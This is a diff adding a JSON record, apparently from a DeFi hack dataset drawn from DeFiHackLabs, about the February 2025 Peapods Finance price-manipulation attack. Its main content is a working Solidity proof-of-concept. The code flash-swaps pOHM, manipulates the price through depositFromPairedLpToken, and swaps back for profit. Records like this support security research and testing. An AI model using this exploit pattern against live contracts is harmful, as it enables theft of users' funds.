@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250208_peapods_finance",
+  "slug": "peapodsfinance_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "Peapods Finance",
+  "attack_date": "2025-02-08",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Peapods Finance - Price Manipulation - Lost: ~ $3,500 - Lost: ~ $3,500",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~ $3,500\n// Attacker : https://etherscan.io/address/0xedee6379fe90bd9b85d8d0b767d4a6deb0dc9dcf\n// Attack Tx : https://etherscan.io/tx/0x2c1a19982aa88bee8a5d9a5dfeb406f2bfe1cfc1213f20e91d91ce3b55c86cc5\n\n// @Analysis\n// Post-mortem : https://blog.solidityscan.com/peapods-finance-hack-analysis-bdc5432107a5\n\naddress constant pOHM = 0x88E08adB69f2618adF1A3FF6CC43c671612D1ca4;\naddress constant PEAS = 0x02f92800F57BCD74066F5709F1Daa1A4302Df875;\naddress constant TokenRewards = 0x7d48D6D775FaDA207291B37E3eaA68Cc865bf9Eb;\n\naddress constant UniswapV2Pair = 0x80e9C48ec41AF7a0Ed6Cf4f3ac979f3538021608;\naddress constant UniswapV3Router = 0xE592427A0AEce92De3Edee1F18E0157C05861564;\n\ncontract PeapodsFinance_exp is Test {\n    address attacker = makeAddr(\"attacker\");\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 21_800_591 - 1);\n\n        vm.label(attacker, \"Attacker\");\n        vm.label(pOHM, \"pOHM\");\n        vm.label(PEAS, \"PEAS\");\n        vm.label(TokenRewards, \"TokenRewards\");\n        vm.label(UniswapV2Pair, \"Uniswap V2: Pair\");\n        vm.label(UniswapV3Router, \"Uniswap V3: Router\");\n\n        vm.deal(attacker, 1 ether);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"Before balance of pOHM\", IERC20(pOHM).balanceOf(attacker), 18);\n\n        vm.startPrank(attacker);\n        AttackerC attC = new AttackerC(attacker);\n        attC.attack();\n        vm.stopPrank();\n\n        emit log_named_decimal_uint(\"After balance of pOHM\", IERC20(pOHM).balanceOf(attacker), 18);\n    }\n}\n\ncontract AttackerC {\n    address attacker;\n\n    constructor(address _attacker) {\n        attacker = _attacker;\n    }\n\n    function attack() public {\n        IUniswapV2Pair(UniswapV2Pair).swap(0, 9_420_000_000_000_000_000_000, address(this), hex\"61\");\n\n        uint256 balanceOfpOHM = IERC20(pOHM).balanceOf(address(this));\n        IERC20(pOHM).transfer(attacker, balanceOfpOHM);\n    }\n\n    function uniswapV2Call(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        IERC20(pOHM).approve(UniswapV3Router, amount1);\n\n        Uni_Router_V3.ExactInputSingleParams memory params = Uni_Router_V3.ExactInputSingleParams({\n            tokenIn: pOHM,\n            tokenOut: PEAS,\n            fee: 10_000,\n            recipient: address(this),\n            deadline: block.timestamp + 100,\n            amountIn: amount1,\n            amountOutMinimum: 1,\n            sqrtPriceLimitX96: 0\n        });\n        uint256 amountOut = Uni_Router_V3(UniswapV3Router).exactInputSingle(params);\n        // console.log(\"amountOut: \", amountOut);\n\n        ITokenRewards(TokenRewards).depositFromPairedLpToken(0, 999);\n\n        uint256 balanceOfPEAS = IERC20(PEAS).balanceOf(address(this));\n        IERC20(PEAS).approve(UniswapV3Router, balanceOfPEAS);\n\n        Uni_Router_V3.ExactInputSingleParams memory params2 = Uni_Router_V3.ExactInputSingleParams({\n            tokenIn: PEAS,\n            tokenOut: pOHM,\n            fee: 10_000,\n            recipient: address(this),\n            deadline: block.timestamp + 100,\n            amountIn: balanceOfPEAS,\n            amountOutMinimum: 1,\n            sqrtPriceLimitX96: 0\n        });\n        uint256 amountOut2 = Uni_Router_V3(UniswapV3Router).exactInputSingle(params2);\n        // console.log(\"amountOut2: \", amountOut2);\n\n        IERC20(pOHM).transfer(UniswapV2Pair, 9_448_345_035_105_315_947_844);\n    }\n}\n\ninterface ITokenRewards {\n    function depositFromPairedLpToken(uint256 _amountTknDepositing, uint256 _slippageOverride) external;\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-02/PeapodsFinance_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~ $3,500"
+  }
+}
